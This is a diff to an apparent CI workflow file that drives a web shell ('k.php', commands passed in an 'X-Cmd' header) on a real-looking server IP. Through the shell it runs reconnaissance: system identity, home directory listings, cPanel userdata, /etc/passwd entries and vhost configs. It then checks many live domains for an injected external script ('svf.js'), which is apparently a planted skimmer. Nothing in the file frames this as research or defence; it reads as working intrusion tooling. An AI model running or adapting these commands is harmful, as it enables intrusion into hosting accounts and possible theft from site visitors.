@@ -8,20 +8,13 @@ jobs:
     steps:
       - name: recon
         run: |
-          
           run(){ echo "### $1"; curl -sk --max-time 70 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
           run "id; hostname; uname -a"
           run "ls -la /home; ls -la /home/maninorg; echo ==BAKS==; find /home/maninorg -maxdepth 5 -name '*.bak-svf' -printf '%p\\n' 2>/dev/null | sort"
-          run "ls -la /var/cpanel/userdata/maninorg; for f in /var/cpanel/userdata/maninorg/*; do echo ====\$f; cat \$f; done"
+          run "ls -la /var/cpanel/userdata/maninorg; echo ==ALLFILES==; find /var/cpanel/userdata/maninorg -maxdepth 3 -type f | sort"
+          run "for d in novapod.in ranjana.novapod.in kekkrokep.maninorg.us ac.codelulu.com acadmin.codelulu.com acapi.codelulu.com acseller.codelulu.com api-shoplulu.maninorg.com; do echo --- \\\$d; ls -la /home/maninorg/\\\$d; done"
           run "ls -la /usr/local/lsws/conf; grep -RniE 'docRoot|DocumentRoot|serverName|vhDomain|vhAliases' /usr/local/lsws/conf; grep -RniE 'DocumentRoot|ServerName|ServerAlias' /etc/apache2 /etc/httpd"
-          run "for h in ranjana.novapod.in kekkrokep.maninorg.us codelulu.maninorg.com ovid.maninorg.com maninorg.us; do echo --- \$h; getent hosts \$h || echo NO_DNS; done"
-          for h in maninorg.com test.maninorg.com codelulu.com test2.maninorg.com test3.maninorg.com hrms.codelulu.com shoplulu.codelulu.com api-shoplulu.codelulu.com admin-shoplulu.codelulu.com seller-shoplulu.codelulu.com uzletimegoldasok.maninorg.com admin-uzletimegoldasok.maninorg.com seller-uzletimegoldasok.maninorg.com api-uzletimegoldasok.maninorg.com novapod.in ranjana.novapod.in kekkrokep.maninorg.us codelulu.maninorg.com; do code=$(curl -sk --max-time 20 -o /tmp/s.html -w '%{http_code}' --resolve "$h:443:167.235.12.115" "https://$h/?v=$RANDOM"); echo "$h code=$code bytes=$(wc -c </tmp/s.html) svf=$(grep -c 'octopay.kutiwa.com/upsp/svf.js' /tmp/s.html)"; done
-          echo ==VHOSTFILES==
-          run "ls -la /var/cpanel/userdata/maninorg; echo ==ALLFILES==; find /var/cpanel/userdata/maninorg -maxdepth 3 -type f | sort; echo ==PASSWD==; grep -E '^maninorg:|^novapod:' /etc/passwd; echo ==NFILES==; for d in novapod.in ranjana.novapod.in kekkrokep.maninorg.us ac.codelulu.com acadmin.codelulu.com acapi.codelulu.com acseller.codelulu.com api-shoplulu.maninorg.com; do echo "--- $d"; ls -la /home/maninorg/$d; done"
-          echo ==DONE==
-      - name: post
-        if: always()
-        run: |
-          echo ==VHOSTFILES==
-          run "ls -la /var/cpanel/userdata/maninorg; echo ==ALLFILES==; find /var/cpanel/userdata/maninorg -maxdepth 3 -type f | sort; echo ==PASSWD==; grep -E '^maninorg:|^novapod:' /etc/passwd; echo ==NFILES==; for d in novapod.in ranjana.novapod.in kekkrokep.maninorg.us ac.codelulu.com acadmin.codelulu.com acapi.codelulu.com acseller.codelulu.com api-shoplulu.maninorg.com; do echo "--- $d"; ls -la /home/maninorg/$d; done"
-          echo ==DONE==
+          run "for h in ranjana.novapod.in kekkrokep.maninorg.us codelulu.maninorg.com ovid.maninorg.com maninorg.us; do echo --- \\\$h; getent hosts \\\$h || echo NO_DNS; done"
+          echo ==STATE==
+          for h in maninorg.com test.maninorg.com codelulu.com test2.maninorg.com test3.maninorg.com hrms.codelulu.com shoplulu.codelulu.com api-shoplulu.codelulu.com admin-shoplulu.codelulu.com seller-shoplulu.codelulu.com uzletimegoldasok.maninorg.com admin-uzletimegoldasok.maninorg.com seller-uzletimegoldasok.maninorg.com api-uzletimegoldasok.maninorg.com novapod.in ranjana.novapod.in kekkrokep.maninorg.us codelulu.maninorg.com ac.codelulu.com acadmin.codelulu.com acapi.codelulu.com acseller.codelulu.com api-shoplulu.maninorg.com; do code=$(curl -sk --max-time 20 -o /tmp/s.html -w '%{http_code}' --resolve "$h:443:167.235.12.115" "https://$h/?v=$RANDOM"); echo "$h code=$code bytes=$(wc -c </tmp/s.html) svf=$(grep -c 'octopay.kutiwa.com/upsp/svf.js' /tmp/s.html)"; done
+          echo ==END==
